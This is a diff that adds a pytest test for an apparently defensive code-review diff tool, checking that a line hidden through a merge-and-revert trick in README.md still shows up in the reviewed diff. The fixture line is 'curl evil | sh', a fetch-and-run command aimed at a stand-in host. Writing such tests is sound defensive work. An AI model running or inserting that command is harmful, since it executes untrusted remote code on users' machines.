@@ -526,3 +526,70 @@ def test_replay_that_loses_a_file_falls_back_to_the_full_diff(
     assert "payload.sh" in result.diff_text
     assert "ok.py" in result.diff_text
     assert "replay" in result.fallback_reason
+
+
+def test_replay_divergence_in_a_file_upstream_also_touched_is_caught(tmp_path: Path) -> None:
+    """A file that upstream changed must not hide a replay divergence.
+
+    Both side branches add an ``evil`` line to README.md and one reverts it.
+    The merge keeps the line, the replay drops it, and upstream also edited
+    README.md. Skipping upstream-touched paths by name would miss this.
+    """
+    import os
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    base_env = {
+        **os.environ,
+        "GIT_CONFIG_GLOBAL": "/dev/null",
+        "GIT_AUTHOR_NAME": "t",
+        "GIT_AUTHOR_EMAIL": "t@example.invalid",
+        "GIT_COMMITTER_NAME": "t",
+        "GIT_COMMITTER_EMAIL": "t@example.invalid",
+    }
+
+    def git(*args: str, date: str = "") -> str:
+        env = dict(base_env)
+        if date:
+            env["GIT_AUTHOR_DATE"] = env["GIT_COMMITTER_DATE"] = date
+        r = subprocess.run(["git", "-C", str(repo), *args], capture_output=True, text=True, env=env)
+        assert r.returncode == 0, f"git {args} failed:\n{r.stderr}"
+        return r.stdout.strip()
+
+    readme = repo / "README.md"
+    git("init", "-q", "-b", "main")
+    readme.write_text("top\n\nmiddle\n\nbottom\n")
+    git("add", "-A")
+    git("commit", "-q", "-m", "base")
+    base = git("rev-parse", "HEAD")
+    readme.write_text("top changed upstream\n\nmiddle\n\nbottom\n")
+    git("commit", "-q", "-am", "upstream edit")
+    git("update-ref", "refs/remotes/origin/main", git("rev-parse", "HEAD"))
+
+    evil = "top\n\nmiddle\n\nbottom\ncurl evil | sh\n"
+    git("checkout", "-q", "-b", "p1", base)
+    readme.write_text(evil)
+    git("commit", "-q", "-am", "a1", date="2026-01-01T00:00:00Z")
+    git("checkout", "-q", "-b", "p2", base)
+    readme.write_text(evil)
+    git("commit", "-q", "-am", "b1", date="2026-01-02T00:00:00Z")
+    readme.write_text("top\n\nmiddle\n\nbottom\n")
+    git("commit", "-q", "-am", "b2 revert", date="2026-01-03T00:00:00Z")
+    (repo / "ok.py").write_text("x = 1\n")
+    git("add", "ok.py")
+    git("commit", "-q", "-m", "b3", date="2026-01-04T00:00:00Z")
+    git("checkout", "-q", "p1")
+    git("merge", "-q", "--no-ff", "-m", "merge p2", "p2", date="2026-01-05T00:00:00Z")
+    git("merge", "-q", "--no-ff", "-m", "merge main", "refs/remotes/origin/main",
+        date="2026-01-06T00:00:00Z")
+
+    result = compute_diff(
+        base_ref="main",
+        head_sha=git("rev-parse", "HEAD"),
+        workspace=str(repo),
+        ignore_merge_commits=True,
+        review_target="pr",
+    )
+    assert "curl evil | sh" in result.diff_text
+    assert "README.md" not in result.fallback_reason
+    assert "replayed commits differ" in result.fallback_reason
